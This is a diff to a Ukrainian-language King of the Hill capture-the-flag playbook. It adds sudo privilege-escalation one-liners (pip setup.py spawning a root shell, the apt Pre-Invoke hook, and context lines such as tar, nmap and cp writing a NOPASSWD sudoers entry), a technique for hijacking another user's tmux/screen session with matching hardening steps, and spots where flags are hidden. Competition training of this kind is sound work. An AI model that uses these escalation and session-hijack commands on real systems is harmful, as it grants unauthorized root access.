@@ -149,6 +149,8 @@ sudo -V | head -1
 | `nmap` | `--interactive` | `sudo nmap --interactive` → ввести `!sh` | ⚠ **Видалено в modern nmap (≥5.0)**; для modern: `TF=$(mktemp); echo 'os.execute("/bin/sh")' > $TF && sudo nmap --script=$TF; rm -f $TF` |
 | `awk` | `system()` | `sudo awk 'BEGIN{system("/bin/sh")}'` | Працює |
 | `env` | аргумент | `sudo env /bin/sh -p` | Працює |
+| `pip` / `pip3` | `--target` + `setup.py` виконується | див. нижче | **THM Lion**: `sudo pip install $TF` запускає `setup.py` від root'а |
+| `apt`/`apt-get` | `APT::Update::Pre-Invoke` | `sudo apt-get -o APT::Update::Pre-Invoke::=/bin/sh update` | Працює, коли в sudoers дозволено apt |
 | `python` | `os.system()` / `os.setuid()` | `sudo python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'` | Працює |
 | `perl` | `POSIX::setuid` / `exec` | `sudo perl -e 'use POSIX qw(setuid);setuid(0);exec "/bin/sh";'` | Працює |
 | `cp` | `--no-preserve` / overwrite | `echo "pwn ALL=(ALL) NOPASSWD:ALL" \| sudo cp /dev/stdin /etc/sudoers.d/99pwn`<br>`sudo cp --no-preserve=mode /bin/sh /tmp/sh` | Працює |
@@ -168,6 +170,11 @@ sudo less /etc/hostname                               # далі набрати 
 sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
 sudo rsync -e 'sh -c "sh 0<&2 1>&2"' 127.0.0.1:/dev/null
 sudo zip /tmp/z.zip /etc/hostname -T --unzip-command="sh -c '/bin/sh'"
+# pip: setup.py виконується від імені того, хто запустив pip (THM Lion):
+TF=$(mktemp -d)
+printf 'import pty; pty.spawn("/bin/bash")\n' > "$TF/setup.py"
+printf 'from setuptools import setup; setup(name="x", version="1")\n' >> "$TF/setup.py"
+sudo pip install "$TF"          # setup.py виконується як root → shell
 # nmap: старий (<5.0) мав --interactive; сучасний (>=5.0) вимагає NSE-скрипт:
 sudo nmap --interactive                               # ⚠ тільки nmap < 5.0 (видалено в modern nmap)
 TF=$(mktemp); echo 'os.execute("/bin/sh")' > $TF && sudo nmap --script=$TF; rm -f $TF  # modern nmap
@@ -959,6 +966,40 @@ mount -o bind /dev/shm/sqashfs/king.txt /root/king.txt   # ← скоринг ч
 `umount2(MNT_DETACH)` для всього, що змонтовано на `king.txt`, `/root` або `/`.
 Перевірено тестом: bind-mount знімається, вміст повертається.
 
+### 11.5.3b Перехоплення чужої tmux/screen-сесії (THM Lion — `TMUX=` трюк)
+
+Найсильніша річ у райтапі Lion, і в нас її не було. Якщо root (або суперник під
+root) тримає сесію в tmux/screen, ти **не** потребуєш ні пароля, ні експлойта —
+достатньо вказати `TMUX` на чужий сокет:
+
+```bash
+# [ЦІЛЬ] знайти чужі мультиплексори
+ls -la /tmp/tmux-* /tmp/.tmux* /var/run/screen 2>/dev/null
+ps -eo user,pid,args | grep -E '[t]mux|[s]creen'
+ls -la /proc/*/fd 2>/dev/null | grep -i 'tmux\|screen'
+
+# [ЦІЛЬ] підключитись до чужого сокета (Lion: TMUX=/.dev/session,1234,0)
+export TMUX=/tmp/tmux-0/default,<PID>,0     # формат: <socket>,<server_pid>,<session>
+tmux                                          # ти вже в чужій сесії, з її правами
+# аналог для screen:
+screen -x <user>/<session>
+```
+
+Чому працює: `tmux` довіряє сокету в `/tmp` (або вказаному через `TMUX`), а не
+перевіряє, чи ти той самий користувач — сокет створюється з правами **того**, хто
+запустив сервер. У райтапі Lion це дало сесію без sudo взагалі.
+
+**Захист (і це те, що варто зробити на своїй горі):**
+```bash
+# [ЦІЛЬ] не лишати root-мультиплексорів; усе робити в ssh-сесії
+tmux kill-server 2>/dev/null; screen -wipe 2>/dev/null
+# якщо tmux справді потрібен — тільки приватний сокет:
+tmux -S /root/.tmux-private new -s work
+chmod 700 /root/.tmux-private
+```
+Наш `kothmon.sh` показує чужі `tmux`/`screen` у секції `proc` (фільтр за
+`tmux|screen`), тож підозрілу сесію видно на дашборді.
+
 ### 11.5.4 Стеження за чужою сесією (їхній `monitoring.md`)
 
 ```bash
@@ -1093,6 +1134,8 @@ printf '%s\n' "$(date -Is) vector=$VEC file=$F" >> /root/.koth-log
 | `/var/backups/*.gz`, дампи БД | читання + `tar -tzf` | там же й креди |
 | таблиці MySQL/Postgres | `mysql -u root` (часто без пароля) | прапорець буває в `flags`-таблиці |
 | `/var/www/html/flag*`, uploads | веб-доступ | інколи лише через LFI |
+| `/usr/games/flag`, `/usr/local/games/flag`, `/geama/flag` | звичайне читання | **THM Fortune**: орги кладуть прапорці в ігрові теки — їх ніхто не перевіряє |
+| `~/.local/games`, `/opt/games`, `/var/games` | звичайне читання | той самий патерн «десь поза очевидним» |
 | env root-процесів | `cap_sys_ptrace` / root | `/proc/PID/environ` |
 | docker-volume / контейнер | група docker (§8) | `/mnt/var/...` |
 | `/root/.ssh/id_rsa` | SUID `cp`/`tar` | ключ = повторний root |
